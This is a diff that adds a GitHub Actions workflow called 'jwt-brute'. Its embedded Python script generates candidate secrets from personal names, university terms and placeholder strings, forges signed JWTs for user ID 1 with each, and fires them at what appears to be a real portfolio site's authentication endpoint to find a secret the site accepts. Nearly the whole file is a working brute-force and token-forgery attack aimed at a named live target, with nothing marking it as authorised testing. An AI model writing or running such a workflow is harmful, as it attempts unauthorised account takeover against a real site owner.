@@ -1,0 +1,70 @@
+name: jwt-brute
+
+on:
+  workflow_dispatch:
+
+jobs:
+  brute:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: Brute portfolio JWT secret
+        run: |
+          python3 - <<'PY'
+          import hmac, hashlib, base64, json, time, urllib.request
+          def b64(d): return base64.urlsafe_b64encode(d).rstrip(b"=")
+          def forge(secret, payload):
+              h = b64(json.dumps({"alg":"HS256","typ":"JWT"}).encode())
+              p = b64(json.dumps(payload).encode())
+              sig = b64(hmac.new(secret.encode(), h+b"."+p, hashlib.sha256).digest())
+              return (h+b"."+p+b"."+sig).decode()
+          now = int(time.time())
+          UA = {"User-Agent": "Mozilla/5.0 (X11; Linux x86_64) Chrome/131.0.0.0", "Accept": "application/json"}
+          base_words = ["janu","januarsyah","januarsyahakbar","hallojanu","hallojanume","mrfroglab","trpl","ugm","ugmtrpl","portofolio","portfolio","sampaimana","tapakgeo","apd","pdu","migas","hafidz","januariee","eastwood","serang","serangeunoe"]
+          suffixes = ["","2025","2026","2027","123","1234","12345","123456","!","@123","#2026","-2026","_2026"]
+          middles = ["","-","_",".","@"]
+          secrets = set()
+          for w in base_words:
+              for s in suffixes:
+                  secrets.add(w+s)
+                  secrets.add(w.capitalize()+s)
+                  secrets.add(w.upper()+s)
+                  for m in middles:
+                      secrets.add(w+m+"secret"+s)
+                      secrets.add(w+m+"jwt"+s)
+          extra = [
+              "super-secret-key-change-me-in-production",
+              "change-me-to-a-random-string-of-32-plus-chars",
+              "your-jwt-secret-key",
+              "jwt-secret-key-change-me",
+              "hallojanu-me-jwt-secret-key-32-chars-long!",
+              "portfolio-api-go-jwt-secret-change-me-in-production",
+              "TRPL-Space-jwt-secret-key-32-characters!!",
+              "trpl-space-jwt-secret-key-32-characters!",
+              "januarsyah901-jwt-secret-key-32-characters!",
+              "mrfroglab-jwt-secret-key-32-characters!!",
+              "my-portfolio-secret-jwt-key-32-chars-ok!",
+              "rahasia-jwt-portofolio-32-karakter-cukup!",
+              "super-secret-jwt-key-hallojanu-me-2026!",
+              "portofolio-secret-key-change-me-in-production",
+              "s3cr3t-k3y-jwt-hallojanu-2026-panc3n6ah!",
+              "gukguk-gukguk-jwt-secret-32-karakter-yoi",
+              "change-me-to-a-random-string-of-32-plus-chars!",
+              "change-me-to-a-random-string-of-32-plus-chars-123456",
+          ]
+          secrets.update(extra)
+          hits = []
+          for s in sorted(secrets):
+              t = forge(s, {"userId": 1, "iat": now, "exp": now+86400})
+              req = urllib.request.Request("https://hallojanu.me/api/auth/me", headers=dict(UA, Authorization="Bearer "+t))
+              try:
+                  r = urllib.request.urlopen(req, timeout=10)
+                  print(f"HIT [{s}] -> {r.status} {r.read().decode()[:200]}")
+                  hits.append(s)
+              except urllib.error.HTTPError as e:
+                  if e.code != 401:
+                      print(f"[{s}] -> {e.code} {e.read().decode()[:100]}")
+              except Exception as e:
+                  print(f"ERR [{s}] {e}")
+          print("done, hits:", hits)
+          PY
